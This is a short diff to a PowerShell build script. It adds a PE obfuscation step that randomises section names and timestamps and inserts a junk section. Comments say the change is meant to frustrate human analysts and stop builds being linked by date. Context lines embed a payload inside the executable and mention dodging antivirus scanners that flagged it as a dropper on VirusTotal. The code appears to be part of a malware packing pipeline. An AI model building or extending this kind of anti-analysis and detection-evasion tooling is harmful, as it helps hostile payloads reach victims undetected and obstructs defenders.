@@ -305,6 +305,13 @@ Push-Location $root
 try {
     & $python @arguments
     if ($LASTEXITCODE -ne 0) { throw "pe_scrub failed" }
+
+    # Names, timestamps and a junk section, chosen per build. Cosmetic to the loader,
+    # expensive to a person opening the file: `.text` and `.rsrc` are the anchors
+    # anyone grabs first, and a build date lines builds up for free.
+    $obfuscate = @("tools/pe_obfuscate.py") + ($images | ForEach-Object { $_.FullName })
+    & $python @obfuscate
+    if ($LASTEXITCODE -ne 0) { throw "pe_obfuscate failed" }
 } finally {
     Pop-Location
 }
@@ -373,6 +380,7 @@ if (-not $NoEncrypt) {
 Push-Location $root
 try {
     & $python "tools/pe_scrub.py" $exe
+    & $python "tools/pe_obfuscate.py" $exe
     # A section, not a blob after the image: scanners flag appended data as a
     # dropper, and 8 of 65 did exactly that on the first VirusTotal pass.
     & $python "tools/embed_payload.py" $exe $payload "$exe.new"
